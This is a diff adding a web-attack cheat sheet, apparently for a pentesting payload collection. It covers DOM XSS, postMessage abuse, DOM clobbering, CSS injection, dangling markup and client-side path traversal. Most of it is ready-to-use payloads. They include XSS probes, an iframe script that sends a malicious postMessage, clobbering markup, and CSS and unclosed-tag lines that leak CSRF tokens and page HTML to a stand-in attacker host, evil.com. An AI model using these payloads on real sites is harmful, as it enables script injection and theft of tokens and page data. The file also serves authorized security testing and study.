@@ -1,0 +1,76 @@
+# Client-Side Gadgets: DOM XSS, postMessage, DOM Clobbering, CSS injection,
+# client-side path traversal, dangling markup, relative-path overwrite.
+# Pairs with xss.txt (reflected/stored) — this is the DOM / client-trust side.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# DOM XSS — sources -> sinks (grep JS for these)
+# ══════════════════════════════════════════════════════════════════════════════
+# SOURCES (attacker-controlled): location.hash, location.search, location.href,
+#   document.URL, document.referrer, window.name, document.cookie, postMessage data,
+#   localStorage/sessionStorage, URL fragments after #, history.state.
+# SINKS (execute): innerHTML, outerHTML, document.write/writeln, insertAdjacentHTML,
+#   eval, setTimeout/setInterval("string"), Function(), location=/location.href=,
+#   element.src/href=, jQuery $(), .html(), .append(), $.globalEval, iframe.srcdoc,
+#   range.createContextualFragment, Element.setAttribute('on...'), Worker(url).
+# Probe payloads (put in the source, watch the sink):
+#foo=<img src=x onerror=alert(document.domain)>
+#"><svg onload=alert(1)>
+javascript:alert(1)                              # when a sink sets href from a source
+# Tools: DOM Invader (Burp), domdig, retire.js, source-map review.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# postMessage ABUSE
+# ══════════════════════════════════════════════════════════════════════════════
+# Find: grep JS for addEventListener("message" with NO e.origin check, or a weak
+#   check (indexOf/startsWith/endsWith/regex that matches evil.target.com.evil).
+# Exploit: host an iframe to the target, then send it a message from your page:
+# <iframe src="https://target.com/widget" id=f></iframe>
+# <script>
+#   f.onload = () => frames[0].postMessage('{"cmd":"render","html":"<img src=x onerror=alert(1)>"}','*');
+# </script>
+# Look for handlers that: write data into innerHTML, eval it, navigate, store a
+# token, or trust an auth message from any origin.
+# Also: a handler that LEAKS data by postMessaging back to '*' -> any framer reads it.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# DOM CLOBBERING (overwrite JS globals/props with HTML — no script needed)
+# ══════════════════════════════════════════════════════════════════════════════
+# When the app reads e.g. window.config.url or document.x and you can inject HTML
+# (but scripts are filtered), clobber it with named elements:
+<a id="config"><a id="config" name="url" href="https://evil.com">
+<form id="x"><input name="y" value="clobbered"></form>   <!-- x.y == the input -->
+<img name="getElementById">                               <!-- clobber document.getElementById -->
+<a id="defaultView">                                       <!-- clobber window props -->
+# Chain: clobber a sanitizer config / a "trusted" URL -> XSS or open redirect.
+# Protecting code uses: hasOwnProperty / typeof === 'function' / Object.freeze.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# CSS INJECTION (no JS) — data exfiltration & defacement
+# ══════════════════════════════════════════════════════════════════════════════
+# Attribute-selector exfil (steal CSRF token / secret char-by-char):
+input[name=csrf][value^="a"]{background:url(https://evil.com/leak?c=a)}
+input[name=csrf][value^="b"]{background:url(https://evil.com/leak?c=b)}
+# @import to pull the next stage, font-face unicode-range leaks, etc.
+<style>@import url(https://evil.com/exfil.css)</style>
+# Where: a param reflected inside a <style> block or a style= attribute.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# DANGLING MARKUP INJECTION (exfil when full XSS is blocked)
+# ══════════════════════════════════════════════════════════════════════════════
+# Leak the rest of the page (incl. CSRF token) to your server via an unclosed tag:
+<img src="https://evil.com/leak?html=
+<base href="https://evil.com/">            <!-- reroute relative resources -->
+# Browsers increasingly block these; try form-action / open-ended attribute variants.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# CLIENT-SIDE PATH TRAVERSAL / RELATIVE-PATH OVERWRITE (RPO) (2023-2024)
+# ══════════════════════════════════════════════════════════════════════════════
+# SPA builds an API path from user input: fetch('/api/'+userInput) and userInput
+# contains ../ -> reach a different, higher-priv API path (CSPT -> CSRF/XSS).
+#   ../admin/delete    %2e%2e%2f    ..%2f    ....//
+# RPO: make a page load a different stylesheet/script by path confusion so a cached
+#   or reflected CSS becomes active. Chain CSPT with an open JSON endpoint -> XSS.
+
+# ── Confirm ──────────────────────────────────────────────────────────────────
+# Execute in a real browser, same-origin. DOM XSS: show the alert(document.domain)
+# fires from an attacker-controlled source. postMessage: show it works cross-origin.
